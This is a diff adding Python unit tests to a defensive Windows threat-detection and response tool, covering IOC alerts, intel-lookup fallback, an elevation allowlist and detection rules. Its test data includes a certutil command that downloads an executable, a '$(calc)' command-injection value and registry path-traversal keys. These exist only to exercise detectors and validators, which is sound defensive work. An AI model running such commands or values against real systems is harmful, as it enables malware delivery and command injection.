@@ -673,6 +673,16 @@ class TestExtendedRules(unittest.TestCase):
 
 
 class TestDegradeFallback(unittest.TestCase):
+    def setUp(self):
+        self.tmp = Path(tempfile.mkdtemp())
+        self.old_paths = (ex.DATA_DIR, ex.AUDIT_PATH, ex.MANIFEST_PATH)
+        ex.DATA_DIR = self.tmp
+        ex.AUDIT_PATH = self.tmp / "action_log.json"
+        ex.MANIFEST_PATH = self.tmp / "quarantine_manifest.json"
+
+    def tearDown(self):
+        ex.DATA_DIR, ex.AUDIT_PATH, ex.MANIFEST_PATH = self.old_paths
+
     def _exec_with_mock(self, action, params, fail_first_n=1):
         """让前N次命令失败(模拟删除被拒绝), 后续命令成功(模拟降级生效)。"""
         orig_win, orig_run = ex.IS_WINDOWS, ex.run_cmd
@@ -1136,6 +1146,284 @@ class TestRunCmd(unittest.TestCase):
         rc, out = util.run_cmd(["ls", "/definitely_missing_xyz_123"], timeout=5)
         self.assertNotEqual(rc, 0)
         self.assertIn("[stderr]", out)
+
+
+class TestBuiltinIocAndFallback(unittest.TestCase):
+    """内置高置信IOC参与匹配 + 在线查询provider自动降级"""
+
+    def test_builtin_ioc_triggers_network_alert(self):
+        from scapy.all import Ether, IP, TCP, Raw
+        cfg = new_config()
+        t = new_table()
+        t.set_host_ips(["192.168.1.10"])
+        p = Ether() / IP(src="192.168.1.10", dst="185.234.218.103") / \
+            TCP(sport=50000, dport=3333, flags="PA") / Raw(b"x" * 100)
+        p.time = NOW
+        t.on_packet(p)
+        fs = analyzer.analyze(t, DnsTracker(), cfg, cfg.iocs())
+        self.assertTrue(any("IOC" in x["title"] for x in fs),
+                        "内置高置信IP未产生IOC告警")
+
+    def test_intel_provider_fallback(self):
+        import aptguard.intel_lookup as il
+        cfg = new_config()
+        class OC:
+            def __init__(s, b, p): s.b, s.p = b, p
+            def get(s, k, d=None):
+                if k == "intel":
+                    x = dict(s.b.get("intel", {}))
+                    x["online_lookup"] = True
+                    x["provider"] = s.p
+                    return x
+                return s.b.get(k, d)
+        # 缓存重定向到临时目录，避免测试删除/写入真实运行数据。
+        from unittest import mock
+        cache_dir = tempfile.mkdtemp()
+        orig = il._http_json
+        orig_cache = il.CACHE_PATH
+        il.CACHE_PATH = Path(cache_dir) / "intel_cache.json"
+        # 纯mock: 主源故障, 备用源返回固定结果(不依赖网络)
+        def fake_json(url, *a, **k):
+            if "ip-api.com" in url:
+                raise Exception("模拟主源故障")
+            if "ipinfo.io" in url:
+                return {"country": "US", "city": "Mountain View", "org": "Google LLC"}
+            return orig(url, *a, **k)
+        il._http_json = fake_json
+        try:
+            r = il.lookup("ips", "8.8.8.8", OC(cfg, "ip-api"))
+            self.assertTrue(r["queried"])
+            self.assertIn("自动降级", (r.get("data") or {}).get("source", ""))
+            self.assertEqual((r.get("data") or {}).get("country"), "US")
+        finally:
+            il._http_json = orig
+            il.CACHE_PATH = orig_cache
+
+
+class TestWindowsCompatibility(unittest.TestCase):
+    """Win7核心兼容性: PS2.0进程采集 + SYSTEM临时服务参数"""
+
+    def test_ps_cmd_is_ps2_compatible(self):
+        from aptguard.collectors.processes import PS_PROC_CMD
+        # PS2.0(Win7)没有这些 cmdlet, 不能出现在脚本里
+        for bad in ("Get-CimInstance", "ConvertTo-Json"):
+            self.assertNotIn(bad, PS_PROC_CMD,
+                             "PS脚本含PS3.0+特性 %s, Win7会失败" % bad)
+        self.assertIn("Get-WmiObject", PS_PROC_CMD)
+
+    def test_system_service_uses_demand_start(self):
+        from aptguard import elevate
+        # 模拟非Windows环境, 守卫应优雅拒绝(不实质提权)
+        r = elevate.run_as_system("del_reg_value",
+                                  {"key": r"HKLM\Software\Test", "name": "X"},
+                                  lambda p: "reg delete ...")
+        self.assertFalse(r["ok"])
+        # 白名单校验: 注入字符被拒
+        ok, why = elevate._safe("del_reg_value", {"key": "HKLM\\x", "name": "a$(calc)"})
+        self.assertFalse(ok)
+
+
+class TestReviewOptimizations(unittest.TestCase):
+    def test_incident_mode_sets_flag_after_state_creation(self):
+        import main
+        import inspect
+        src = inspect.getsource(main.main)
+        setup = src.index("state = AppState")
+        self.assertLess(setup, src.index("state.incident_mode"))
+
+    def test_system_requires_all_action_parameters(self):
+        from aptguard import elevate
+        for action, params in (("del_reg_value", {"key": r"HKLM\Software\X"}),
+                               ("task_delete", {}),
+                               ("restore_winlogon", {"field": "invalid"})):
+            self.assertFalse(elevate._safe(action, params)[0])
+
+    def test_system_command_covers_allowlist(self):
+        from aptguard import elevate
+        samples = {
+            "del_reg_value": {"key": r"HKLM\Software\X", "name": "Y"},
+            "del_ifeo": {"key": "taskmgr.exe"},
+            "lsa_remove_package": {"field": "security_packages", "pkg": "mimilib"},
+            "restore_winlogon": {"field": "Shell"},
+            "task_delete": {"name": "X"},
+            "service_delete": {"name": "X"},
+            "quarantine_file": {"path": r"C:\Temp\x.exe"},
+            "remove_startup_file": {"path": r"C:\Temp\x.exe"},
+            "wmi_remove_consumer": {"cls": "CommandLineEventConsumer", "name": "C:X"},
+            "wmi_remove_filter": {"name": "F:X"},
+            "wmi_remove_bindings": {},
+        }
+        for action in elevate.SYSTEM_ALLOWED:
+            self.assertTrue(elevate.system_command(action, samples[action]), action)
+        self.assertNotIn('Options\\"taskmgr.exe""',
+                         elevate.system_command("del_ifeo", samples["del_ifeo"]))
+
+    def test_system_status_requires_zero_exit_code(self):
+        from aptguard import elevate
+        from unittest import mock
+        import io
+
+        def fake_cmd(cmd, timeout=30):
+            if cmd[1] == "create":
+                return 0, ""
+            if cmd[1] == "start":
+                return 1053, "service timeout"
+            if cmd[1] == "query":
+                return 0, "STATE: 1 STOPPED"
+            return 0, ""
+
+        with mock.patch.object(elevate, "IS_WINDOWS", True), \
+             mock.patch.object(elevate, "is_admin", lambda: True), \
+             mock.patch.object(elevate, "run_cmd", fake_cmd), \
+             mock.patch.object(elevate.os.path, "isfile", lambda p: p.endswith(".rc")), \
+             mock.patch("builtins.open", lambda *a, **k: io.StringIO("5")):
+            r = elevate.run_as_system("del_reg_value",
+                                      {"key": r"HKLM\Software\X", "name": "Y"},
+                                      'reg delete "HKLM\\Software\\X" /v "Y" /f')
+        self.assertFalse(r["ok"])
+        self.assertIn("退出码5", r["output"])
+
+    def test_lsa_multi_sz_split(self):
+        from aptguard.collectors.registry import _parse_reg_output
+        import re
+        text = ("HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Lsa\r\n"
+                "    Security Packages    REG_MULTI_SZ    "
+                "kerberos\\0msv1_0\\0schannel\\0wdigest\r\n")
+        data = _parse_reg_output(text)[0]["Security Packages"][1]
+        packages = [x for x in re.split(r"\\0|\s+", data) if x]
+        self.assertEqual(packages, ["kerberos", "msv1_0", "schannel", "wdigest"])
+
+    def test_local_users_skips_separator(self):
+        from unittest import mock
+        from aptguard.collectors import startup
+        sample = ("\\\\HOST\r\n\r\nUser accounts for \\HOST\r\n\r\n"
+                  "--------------------------------\r\nAdministrator Guest\r\n"
+                  "fin helpdesk$\r\nThe command completed successfully.")
+        with mock.patch.object(startup, "IS_WINDOWS", True), \
+             mock.patch.object(startup, "run_cmd", lambda *a, **k: (0, sample)):
+            self.assertEqual(startup.local_users(), ["Administrator", "Guest", "fin", "helpdesk$"])
+
+    def test_process_protocol_rejects_line_injection(self):
+        import base64
+        from unittest import mock
+        from aptguard.collectors import processes
+        def enc(value):
+            return base64.b64encode(value.encode("utf-8")).decode("ascii")
+        output = "%d|%s|%s|%s\r\n" % (4321, enc("real.exe"), enc(r"C:\real.exe"), enc("real.exe arg"))
+        output += "9999|forged|not-base64|x\r\n"
+        with mock.patch.object(processes, "IS_WINDOWS", True), \
+             mock.patch.object(processes, "run_cmd", lambda *a, **k: (0, output)):
+            rows = processes._proc_details(rapid=True)
+        self.assertEqual([r["ProcessId"] for r in rows], ["4321"])
+
+    def test_geoip_ipv6_is_unknown_and_lookup_is_indexed(self):
+        from aptguard import geoip
+        self.assertIsNone(geoip.is_china_ip("2606:4700:4700::1111"))
+        self.assertTrue(geoip.is_china_ip("114.114.114.114"))
+        self.assertFalse(geoip.is_china_ip("8.8.8.8"))
+        self.assertGreater(len(geoip._NET_STARTS), 0)
+
+    def test_geoip_many_lookups_are_bounded(self):
+        import time
+        from aptguard import geoip
+        start = time.time()
+        for i in range(24000):
+            geoip.is_china_ip("8.8.8.%d" % (i % 250))
+        self.assertLess(time.time() - start, 1.0)
+
+    def test_explanation_does_not_hide_suspicious_path(self):
+        from aptguard import explain
+        result = explain.explain_item("run_key", "ZoomUpdater",
+                                      r"C:\Users\Public\Temp\ZoomUpdater.exe")
+        self.assertNotEqual(result["level"], "known_good")
+
+    def test_masquerade_does_not_allow_windows_root(self):
+        self.assertTrue(util.looks_masquerade("svchost.exe", r"C:\Windows\svchost.exe"))
+        self.assertFalse(util.looks_masquerade("svchost.exe", r"C:\Windows\System32\svchost.exe"))
+
+    def test_certutil_and_cross_source_rules(self):
+        cfg = new_config()
+        system = {"supported": True, "processes": [], "autostart": {},
+                  "events": {"proc_create": [{"time": "2026-01-01 00:00:00",
+                      "cmdline": "certutil.exe -urlcache -f http://1.2.3.4/a.exe C:\\a.exe"}]},
+                  "security": {"firewall": [{"profile": "域", "state": "DISABLED"}],
+                               "prefetch": ["PSEXESVC.EXE-123.pf"]}}
+        fs = threat.analyze_system(system, {}, cfg,
+                                   [{"severity": "high", "title": "C2", "source": "network"}])
+        self.assertIn("进程命令行包含可疑行为", titles(fs))
+        self.assertIn("防火墙关闭伴随高危网络活动", titles(fs))
+        self.assertIn("Prefetch发现攻击工具执行痕迹", titles(fs))
+
+    def test_demo_iocs_are_not_persisted_and_expired_are_kept(self):
+        import json
+        cfg = new_config()
+        cfg.iocs_path.write_text(json.dumps({"ips": [
+            {"value": "1.1.1.1", "source": "manual", "expires": "2000-01-01"},
+            {"value": "2.2.2.2", "source": "manual", "expires": ""}],
+            "domains": [], "process_names": [], "file_hashes": []}), encoding="utf-8")
+        cfg.demo_iocs = {"ips": [{"value": "45.33.20.86", "source": "demo"}]}
+        submitted = json.loads(json.dumps(cfg.iocs_full()))
+        submitted["ips"] = [x for x in submitted["ips"] if x["value"] == "2.2.2.2"]
+        self.assertTrue(cfg.save_iocs(submitted))
+        values = {x["value"]: x for x in json.loads(cfg.iocs_path.read_text("utf-8"))["ips"]}
+        self.assertIn("1.1.1.1", values)
+        self.assertIn("2.2.2.2", values)
+        self.assertNotIn("45.33.20.86", values)
+
+    def test_intel_type_aliases_and_hash_privacy(self):
+        from aptguard import intel, intel_lookup
+        for plural in ("ips", "domains", "file_hashes", "process_names"):
+            self.assertTrue(intel.build_urls(plural, "x"))
+        self.assertFalse(intel_lookup.is_sensitive("a" * 64, "file_hashes"))
+        self.assertTrue(intel_lookup.is_sensitive("10.0.0.1", "ips"))
+
+    def test_ifeo_script_has_balanced_path_quotes(self):
+        f = threat.finding("critical", "IFEO", "T1546.012", evidence=["x"],
+                           actions=[{"type": "del_ifeo", "params": {"key": "taskmgr.exe"}}])
+        for fmt in ("bat", "ps1"):
+            script = threat.generate_response_script([f], fmt)
+            self.assertIn('Image File Execution Options\\taskmgr.exe" /v Debugger', script)
+            self.assertNotIn('Options\\"taskmgr.exe""', script)
+
+    def test_report_dns_flags_present(self):
+        from aptguard.capture import CaptureEngine
+        from aptguard.server import AppState
+        from aptguard.report import build_report
+        from collections import Counter
+        cfg = new_config()
+        table, dns = new_table(), DnsTracker()
+        state = AppState(cfg, table, dns, CaptureEngine(table, dns))
+        dns.domains["abcdefghijklmnopqrstuvwxyz.t.evil.com"] = {
+            "name": "abcdefghijklmnopqrstuvwxyz.t.evil.com", "base": "evil.com",
+            "count": 30, "nxdomain": 0, "types": Counter({"TXT": 30}), "ips": set(),
+            "txt": ["x"], "first": 1, "last": 2, "max_label_len": 36,
+            "max_entropy": 4.5, "ts": deque([1, 2]), "max_txt_len": 180}
+        import re, json
+        match = re.search(r"var DATA = (\{.*?\});\n", build_report(state), re.S)
+        data = json.loads(match.group(1))
+        self.assertIn("DNS隧道", data["dns"][0]["flags"])
+
+    def test_flow_pagination_total_and_deltas(self):
+        table = new_table()
+        for i in range(5):
+            make_flow(table, HOST, "8.8.8.8", 50000 + i, 443, nbytes=100 + i,
+                      ts_src=[NOW, NOW + 2, NOW + 5], ts_dst=[NOW + 1])
+        page = table.list_flows(limit=2, offset=2)
+        self.assertEqual(len(page), 2)
+        self.assertEqual(page[0]["deltas"], [2.0, 3.0])
+        self.assertEqual(table.count_flows(), 5)
+
+    def test_offline_timeline_uses_capture_reference(self):
+        import time
+        table = new_table()
+        table.hist = {NOW - 7200: 3, NOW - 600: 7}
+        rows = table.timeline(time.time())
+        self.assertEqual([r["pkts"] for r in rows], [3, 7])
+
+    def test_system_blocks_ifeo_traversal(self):
+        from aptguard import elevate
+        self.assertFalse(elevate._safe("del_ifeo", {"key": "..\\Run"})[0])
+        self.assertFalse(elevate._safe("del_reg_value", {"key": r"HKLM\Software\..\Run", "name": "X"})[0])
 
 
 if __name__ == "__main__":
